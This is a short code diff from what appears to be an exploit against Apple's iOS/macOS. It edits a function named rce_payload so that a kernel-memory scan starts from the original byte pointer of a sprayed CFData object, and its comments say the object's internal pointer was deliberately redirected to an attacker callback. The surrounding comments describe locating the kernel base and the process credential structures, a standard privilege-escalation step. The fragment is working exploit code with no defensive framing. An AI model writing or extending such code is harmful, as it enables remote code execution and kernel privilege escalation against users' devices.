@@ -479,9 +479,10 @@ static void rce_payload(void) {
     // kernel base, and from there current_proc / ucred.
     {
         uint64_t found = 0, kmin = ~0ULL, kmax = 0;
-        // our own heap: the CFData spray we just walked through
-        uint8_t *base = (uint8_t *)(uintptr_t)(g_rce_cfd ? (uintptr_t)CFDataGetBytePtr((CFDataRef)g_rce_cfd) : 0);
-        if (!base) base = (uint8_t *)&g_rce_canary;
+        // Scan the ORIGINAL byte pointer of the victim.  CFDataGetBytePtr() is
+        // useless here: we deliberately rewrote _bytes to point at our callback,
+        // so it no longer describes the spray.
+        uint8_t *base = (uint8_t *)(uintptr_t)d0_bytes;
         AvePost([NSString stringWithFormat:@"112611 RCE: kernel scan from %#llx (256 KiB)",
                   (unsigned long long)(uintptr_t)base]);
         uint64_t *w = (uint64_t *)base;
